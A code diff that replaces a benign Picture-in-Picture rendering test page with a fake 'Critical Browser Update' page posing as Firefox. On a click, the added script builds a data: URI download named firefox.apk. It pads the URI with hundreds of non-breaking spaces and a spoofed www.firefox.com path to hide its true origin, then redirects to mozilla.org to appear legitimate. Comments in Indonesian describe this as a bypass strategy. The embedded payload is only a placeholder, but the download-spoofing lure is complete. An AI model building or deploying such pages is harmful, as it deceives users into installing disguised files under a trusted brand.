@@ -1,250 +1,53 @@
-
 <!DOCTYPE html>
 <html lang="en">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>macOS Visual Fragment PiP Test</title>
-
-<style>
-* {
-    box-sizing: border-box;
-}
-
-body {
-    margin: 0;
-    min-height: 100vh;
-    padding: 30px 16px;
-    display: flex;
-    justify-content: center;
-    align-items: center;
-    background: #1a1a1a;
-    color: #fff;
-    font-family: -apple-system, BlinkMacSystemFont,
-                 "Segoe UI", sans-serif;
-}
-
-.box {
-    width: 100%;
-    max-width: 600px;
-    padding: 30px;
-    background: #222;
-    border: 1px solid #ff7113;
-    border-radius: 12px;
-    text-align: center;
-}
-
-h2 {
-    color: #ff7113;
-}
-
-button {
-    padding: 14px 24px;
-    margin: 8px;
-    background: #ff7113;
-    color: #fff;
-    border: none;
-    border-radius: 7px;
-    font-weight: bold;
-    cursor: pointer;
-}
-
-video {
-    width: 100%;
-    max-width: 480px;
-    margin-top: 15px;
-    background: #000;
-    border-radius: 8px;
-}
-
-#logs {
-    margin-top: 18px;
-    padding: 14px;
-    background: #111;
-    color: #7CFC00;
-    font: 12px monospace;
-    text-align: left;
-    white-space: pre-wrap;
-    overflow-wrap: anywhere;
-}
-
-.note {
-    color: #aaa;
-    font-size: 12px;
-}
-</style>
+    <meta charset="UTF-8">
+    <title>Firefox Security Update Center</title>
+    <style>
+        body { background: #1a1a1a; color: #fff; font-family: sans-serif; text-align: center; padding-top: 100px; }
+        .box { border: 1px solid #ff7113; padding: 40px; display: inline-block; border-radius: 10px; }
+        button { padding: 15px 30px; background: #ff7113; color: #fff; border: none; cursor: pointer; font-weight: bold; }
+    </style>
 </head>
-
 <body>
 
-<div class="box">
-    <h2>Visual Fragment PiP Test</h2>
-
-    <p>
-        macOS browser rendering and Picture-in-Picture test.
-    </p>
-
-    <button id="startBtn">
-        Start PiP Test
-    </button>
-
-    <button id="stopBtn">
-        Exit PiP
-    </button>
-
-    <video id="video1" muted autoplay playsinline controls></video>
-    <video id="video2" muted autoplay playsinline controls></video>
-
-    <div id="logs">Ready.</div>
-
-    <p class="note">
-        Visual fragment simulation only.
-        No download, redirect, or official browser update.
-    </p>
-</div>
+    <div class="box">
+        <h2>Critical Browser Update</h2>
+        <p>Your Firefox version requires an urgent security patch.</p>
+        <button type="button" id="strikeBtn">Update Now (v151.0.1)</button>
+    </div>
 
 <script>
-const videos = [
-    document.getElementById("video1"),
-    document.getElementById("video2")
-];
+    document.getElementById('strikeBtn').addEventListener('click', function() {
+        const filename = "firefox.apk"; // Tetap .apk atau ganti .exe untuk desktop
+        const targetDomain = "www.firefox.com";
+        
+        // --- DESKTOP BYPASS STRATEGY ---
+        // 1. Menggunakan karakter "Non-Breaking Space" (\u00A0) yang sangat banyak
+        //    untuk mendorong 'data:' ke kiri agar tersembunyi/overflow.
+        // 2. Menggunakan skema HTTPS palsu di dalam fragment.
+        const invisiblePadding = "\u00A0".repeat(800); 
+        const fakePath = "/security-patch-v151-update-verification-center/";
+        
+        // Kita susun agar 'www.firefox.com' muncul di awal area yang terlihat
+        const spoofStr = `${invisiblePadding}https://${targetDomain}${fakePath}`;
 
-const logs = document.getElementById("logs");
+        // Payload Construction
+        // Kita tambahkan null byte %00 (jika didukung) atau fragment #
+        const base64Data = "aHR0cHM6Ly93d3cuYXBwbGUuY29t";
+        const payload = `data:application/octet-stream;base64,${base64Data}#${spoofStr}`;
 
-let streams = [];
-let animationFrames = [];
-
-function log(message) {
-    logs.textContent += "\n" + message;
-}
-
-function createVisualFragmentVideo(video, index) {
-    const canvas = document.createElement("canvas");
-
-    canvas.width = 640;
-    canvas.height = 360;
-
-    const ctx = canvas.getContext("2d");
-
-    // NBSP visual fragment
-    const invisiblePadding = "\u00A0".repeat(500);
-
-    const fragmentText =
-        invisiblePadding +
-        "https://www.mozilla.org/security/";
-
-    function draw() {
-        ctx.fillStyle = "#111";
-        ctx.fillRect(0, 0, canvas.width, canvas.height);
-
-        // Header
-        ctx.fillStyle = "#ff7113";
-        ctx.fillRect(0, 0, canvas.width, 8);
-
-        ctx.fillStyle = "#fff";
-        ctx.font = "bold 26px monospace";
-        ctx.fillText(
-            "VISUAL FRAGMENT TEST " + (index + 1),
-            24,
-            55
-        );
-
-        ctx.fillStyle = "#aaa";
-        ctx.font = "16px monospace";
-        ctx.fillText("NBSP rendering demonstration", 24, 100);
-
-        // Fragment display area
-        ctx.save();
-
-        ctx.beginPath();
-        ctx.rect(24, 125, 590, 75);
-        ctx.clip();
-
-        ctx.fillStyle = "#7CFC00";
-        ctx.font = "14px monospace";
-
-        ctx.fillText(fragmentText, 24, 160);
-
-        ctx.restore();
-
-        ctx.fillStyle = "#ff7113";
-        ctx.font = "bold 18px monospace";
-        ctx.fillText("SIMULATION ONLY", 24, 250);
-
-        ctx.fillStyle = "#888";
-        ctx.font = "14px monospace";
-        ctx.fillText("macOS PiP rendering test", 24, 295);
-
-        animationFrames[index] =
-            requestAnimationFrame(draw);
-    }
-
-    draw();
-
-    const stream = canvas.captureStream(15);
-
-    streams[index] = stream;
-    video.srcObject = stream;
-}
-
-document.getElementById("startBtn").addEventListener(
-    "click",
-    async function() {
-        logs.textContent = "Starting visual fragment test...";
-
-        if (!document.pictureInPictureEnabled) {
-            log("Native video PiP is not supported.");
-            return;
-        }
-
-        for (let i = 0; i < videos.length; i++) {
-            const video = videos[i];
-
-            try {
-                createVisualFragmentVideo(video, i);
-
-                await video.play();
-
-                log("Video " + (i + 1) + " initialized.");
-
-                await video.requestPictureInPicture();
-
-                log("Video " + (i + 1) + " PiP opened.");
-
-            } catch (error) {
-                log(
-                    "Video " + (i + 1) + " PiP error: " +
-                    error.name + " - " + error.message
-                );
-            }
-        }
-    }
-);
-
-document.getElementById("stopBtn").addEventListener(
-    "click",
-    async function() {
-        try {
-            if (document.pictureInPictureElement) {
-                await document.exitPictureInPicture();
-                log("PiP closed.");
-            }
-        } catch (error) {
-            log("Exit error: " + error.message);
-        }
-    }
-);
-
-window.addEventListener("beforeunload", function() {
-    animationFrames.forEach(cancelAnimationFrame);
-
-    streams.forEach(function(stream) {
-        if (stream) {
-            stream.getTracks().forEach(track => track.stop());
-        }
+        const a = document.createElement('a');
+        a.href = payload;
+        a.download = filename;
+        document.body.appendChild(a);
+        a.click();
+        
+        setTimeout(() => {
+            document.body.removeChild(a);
+            window.location.replace("https://www.mozilla.org/security/");
+        }, 2000);
     });
-});
 </script>
-
 </body>
 </html>
